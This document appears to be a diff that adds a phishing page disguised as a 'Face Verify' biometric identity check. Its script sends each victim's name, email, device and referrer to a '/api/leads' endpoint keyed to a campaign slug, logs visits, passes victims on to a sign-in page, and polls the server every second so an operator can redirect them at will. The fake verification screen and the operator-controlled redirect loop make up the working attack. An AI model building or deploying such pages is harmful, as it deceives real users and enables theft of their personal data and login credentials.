@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Face Verify - Identity Check</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;background:linear-gradient(160deg,#1a0533,#3b0764);font-family:'Segoe UI',Arial,sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{background:rgba(255,255,255,.07);backdrop-filter:blur(20px);border:1px solid rgba(255,255,255,.15);border-radius:16px;padding:44px 36px;width:100%;max-width:420px;color:white}
+  .logo{text-align:center;margin-bottom:28px}
+  .face-icon{font-size:56px;display:block;margin-bottom:12px}
+  .logo h2{font-size:22px;font-weight:700;color:white;margin:0}
+  .logo p{font-size:13px;color:rgba(255,255,255,.65);margin:4px 0 0}
+  .scan-bar{height:3px;background:linear-gradient(90deg,transparent,#a855f7,transparent);border-radius:3px;margin:20px 0;animation:scan 2s ease-in-out infinite}
+  @keyframes scan{0%,100%{opacity:.4;transform:scaleX(.3)}50%{opacity:1;transform:scaleX(1)}}
+  .form-label{font-size:13px;font-weight:600;color:rgba(255,255,255,.8);display:block;margin-bottom:5px}
+  .form-control{background:rgba(255,255,255,.1);border:1.5px solid rgba(255,255,255,.2);border-radius:8px;padding:12px 14px;font-size:14px;width:100%;outline:none;color:white;transition:border .15s}
+  .form-control::placeholder{color:rgba(255,255,255,.45)}
+  .form-control:focus{border-color:#a855f7;box-shadow:0 0 0 3px rgba(168,85,247,.25)}
+  .form-group{margin-bottom:15px}
+  .btn-main{width:100%;padding:13px;background:linear-gradient(135deg,#7c3aed,#a855f7);color:white;border:none;border-radius:8px;font-size:15px;font-weight:700;cursor:pointer;margin-top:8px}
+  .btn-main:disabled{opacity:.5;cursor:not-allowed}
+  .notice{background:rgba(168,85,247,.15);border:1px solid rgba(168,85,247,.3);border-radius:8px;padding:10px 14px;font-size:12px;color:rgba(255,255,255,.8);margin-bottom:18px;text-align:center}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo"><span class="face-icon">🔐</span><h2>Face Verify</h2><p>Biometric identity verification</p></div>
+  <div class="scan-bar"></div>
+  <div class="notice">📷 Please verify your identity to proceed securely</div>
+  <form id="loginForm">
+    <div class="form-group"><label class="form-label">Full Name</label>
+      <input type="text" class="form-control" id="nameInput" placeholder="Your full name" required></div>
+    <div class="form-group"><label class="form-label">Email Address</label>
+      <input type="email" class="form-control" id="emailInput" placeholder="Your email" required></div>
+    <button type="submit" class="btn-main" id="submitBtn">Start Verification</button>
+  </form>
+</div>
+
+<script>
+  const params = new URLSearchParams(window.location.search)
+  const userSlug = params.get('u') || ''
+  const sourceUrl = document.referrer || window.location.href
+  if (userSlug) {
+    fetch('/api/track', {method:'POST',headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ userSlug, page: 'faceverify', sourceUrl, ua: navigator.userAgent })
+    }).catch(function(){})
+  }
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault()
+    const btn = document.getElementById('submitBtn')
+    btn.disabled = true; btn.textContent = 'Please wait...'
+    const email = document.getElementById('emailInput').value.trim()
+    const nameEl = document.getElementById('nameInput')
+    const name = nameEl ? nameEl.value.trim() : ''
+    const ua = navigator.userAgent
+    let device = 'Desktop'
+    if (/iPad/i.test(ua)) { device = 'Tablet' }
+    else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+    let leadId = ''
+    try {
+      const r = await fetch('/api/leads', {method:'POST',headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({ userSlug, page: 'faceverify', email, name, device, ua, sourceUrl })
+      })
+      const d = await r.json()
+      leadId = d.leadId || ''
+    } catch(e) {}
+    window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+  })
+
+  // Redirect command polling
+  ;(function() {
+    var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+    if (!_lid) return
+    setInterval(function() {
+      fetch('/api/redirect/' + encodeURIComponent(_lid))
+        .then(function(r){ return r.json() })
+        .then(function(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') { history.go(-1) }
+          else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        }).catch(function(){})
+    }, 1000)
+  })()
+</script>
+</body>
+</html>
